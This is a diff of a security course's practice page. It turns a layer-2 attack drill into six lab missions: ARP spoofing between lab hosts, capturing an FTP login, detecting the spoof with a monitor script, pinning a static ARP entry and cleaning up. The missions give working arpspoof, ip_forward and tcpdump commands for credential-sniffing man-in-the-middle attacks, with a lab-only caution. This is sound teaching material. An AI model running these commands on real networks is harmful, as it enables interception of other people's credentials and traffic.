@@ -1,27 +1,227 @@
-# Week 14 · Layer-2 & LAN attacks — Practice session
+# Week 14 · Practice: six missions
 
-> Time: ~30–45 min. One guided drill, one from-memory drill. **Lab-only — these attacks are disruptive and illegal off your own network.**
+> [!CAUTION]
+> Use only your own isolated lab (`192.168.56.0/24`) or the sample files.
 
-## Do this
+```mermaid
+flowchart LR
+  M1["1. Read the notebook<br/>5 min"]
+  M2["2. See the lie first<br/>10 min"]
+  M3["3. Sit in the middle<br/>15 min"]
+  M4["4. Catch yourself<br/>10 min"]
+  M5["5. Pin and retry<br/>10 min"]
+  M6["6. Clean up<br/>5 min"]
+  B["Boss: teach it"]
+  M1 --> M2 --> M3 --> M4 --> M5 --> M6 --> B
+  style M1 fill:#0f7a45,color:#fff,stroke:#0f7a45
+  style M2 fill:#1363d2,color:#fff,stroke:#1363d2
+  style M3 fill:#6a35c9,color:#fff,stroke:#6a35c9
+  style M4 fill:#94552c,color:#fff,stroke:#94552c
+  style M5 fill:#b82424,color:#fff,stroke:#b82424
+  style M6 fill:#0b6f80,color:#fff,stroke:#0b6f80
+  style B fill:#1b1a17,color:#ffcb2e,stroke:#ffcb2e
+```
 
-- [ ] **Guided room — TryHackMe "ARP" / "Layer 2 MAC Flooding & ARP Spoofing" (free tiers).** Good options: `tryhackme.com/room/layer2` (L2 attacks) or the Wireshark/ARP tasks in the networking path. They demonstrate ARP poisoning and MAC flooding against targets THM provides — legal practice. Work the ARP-spoofing section.
-- [ ] **From-memory drill on YOUR lab (no notes).** All three VMs up; snapshot first. Without looking at `02-lab.md`:
-  1. On `.30`, record the gateway's real MAC (`ip neigh show 192.168.56.1`).
-  2. On Kali, enable `ip_forward`, then `arpspoof` both directions between `.30` and `.1`.
-  3. Confirm on `.30` that the gateway now resolves to **Kali's** MAC.
-  4. Capture on Kali and have `.30` log in to Metasploitable's FTP — recover the `USER`/`PASS` from the MITM capture.
-  5. Pin a **static ARP** entry on `.30` and show the spoof no longer moves it.
-  6. Run `arp_monitor.py` on an ARP capture and confirm it alerts; write both the attack and the two defences (static ARP + which switch control) into `notes.md`.
+Try first. Then the hint. Then the commands.
 
-## Success criteria
+## 🟩 Mission 1: Read the notebook (5 min)
 
-Unaided, you can establish an ARP-spoof MITM between two lab hosts, prove it by the changed ARP cache, capture a credential that was never sent to you, **detect** it with `arp_monitor.py`, and **defeat** it with a static ARP entry — and name the switch control that fixes each L2 attack at scale. Bonus: exhaust a small DHCP pool with a starvation flood and explain rogue DHCP in two sentences.
+**Goal:** Write down the real MAC of .20 as the victim sees it.
 
-## Optional — revisit later
+<details><summary>💡 Hint</summary>
 
-- [ ] *Optional:* try `bettercap` instead of `arpspoof` — its `net.probe`, `arp.spoof` and `net.sniff` modules are the modern all-in-one; worth knowing for Level 3.
-- [ ] *Optional:* read how **802.1X** + RADIUS actually authenticates a port — you'll meet it again in the zero-trust architecture week (Level 5).
+Ping first so there is an entry.
 
-## Blockers / notes
+</details>
+
+<details><summary>⌨️ Commands</summary>
+
+**Victim .30**
+
+```bash
+ping -c1 192.168.56.20
+```
+
+**Victim .30**
+
+```bash
+ip neigh show 192.168.56.20
+```
+
+</details>
+
+- [ ] **Done when:** You have the real MAC on paper.
+
+## 🟦 Mission 2: See the lie first (10 min)
+
+**Goal:** Read a forged reply and the sample capture without sending anything.
+
+<details><summary>💡 Hint</summary>
+
+One script prints, one tool reads.
+
+</details>
+
+<details><summary>⌨️ Commands</summary>
+
+**Week folder**
+
+```bash
+python3 demo/craft_arp.py
+```
+
+**Week folder**
+
+```bash
+tshark -r demo/samples/arp-spoof.pcap | head
+```
+
+</details>
+
+- [ ] **Done when:** You can point to the claimed IP and the claiming MAC.
+
+## 🟪 Mission 3: Sit in the middle (15 min)
+
+**Goal:** Make the victim and .20 both believe you, then read an FTP login.
+
+<details><summary>💡 Hint</summary>
+
+Forwarding first. Two arpspoof terminals. Lie about .20, not about .1.
+
+</details>
+
+<details><summary>⌨️ Commands</summary>
+
+**Kali**
+
+```bash
+echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward
+```
+
+**Kali, terminal 1**
+
+```bash
+sudo arpspoof -i eth1 -t 192.168.56.30 192.168.56.20
+```
+
+**Kali, terminal 2**
+
+```bash
+sudo arpspoof -i eth1 -t 192.168.56.20 192.168.56.30
+```
+
+**Kali, terminal 3**
+
+```bash
+sudo tcpdump -i eth1 -A 'tcp port 21'
+```
+
+**Victim .30**
+
+```bash
+ftp 192.168.56.20
+```
+
+</details>
+
+- [ ] **Done when:** You saw USER and PASS on Kali.
+
+## 🟫 Mission 4: Catch yourself (10 min)
+
+**Goal:** Detect the spoof from a capture.
+
+<details><summary>💡 Hint</summary>
+
+Capture only ARP while the attack runs.
+
+</details>
+
+<details><summary>⌨️ Commands</summary>
+
+**Kali**
+
+```bash
+sudo timeout 10 tcpdump -i eth1 -w arp.pcap arp
+```
+
+**Week folder**
+
+```bash
+python3 demo/arp_monitor.py arp.pcap
+```
+
+</details>
+
+- [ ] **Done when:** The detector printed ALERT for the address you faked.
+
+## 🟥 Mission 5: Pin and retry (10 min)
+
+**Goal:** Make the victim immune for .20, then attack again.
+
+<details><summary>💡 Hint</summary>
+
+Use a permanent entry with the MAC from mission 1.
+
+</details>
+
+<details><summary>⌨️ Commands</summary>
+
+**Victim .30**
+
+```bash
+sudo ip neigh replace 192.168.56.20 lladdr <real MAC> dev enp0s8 nud permanent
+```
+
+**Victim .30**
+
+```bash
+ip neigh show 192.168.56.20
+```
+
+</details>
+
+- [ ] **Done when:** The entry stays PERMANENT and Kali sees no login.
+
+## 🟨 Mission 6: Clean up (5 min)
+
+**Goal:** Leave the lab as you found it.
+
+<details><summary>💡 Hint</summary>
+
+Stop the lies, turn forwarding off, remove the pin.
+
+</details>
+
+<details><summary>⌨️ Commands</summary>
+
+**Kali**
+
+```bash
+echo 0 | sudo tee /proc/sys/net/ipv4/ip_forward
+```
+
+**Victim .30**
+
+```bash
+sudo ip neigh flush all
+```
+
+**Victim .30**
+
+```bash
+sudo ip neigh del 192.168.56.20 dev enp0s8
+```
+
+</details>
+
+- [ ] **Done when:** ip_forward is 0 and no permanent entry is left.
+
+## 🏁 Boss level: teach it (20 min)
+
+Draw the victim, the server and the attacker. Show the two lies. Then name one switch control for ARP and one for DHCP.
+
+- [ ] Done
+
+## My notes / blockers
 
 -
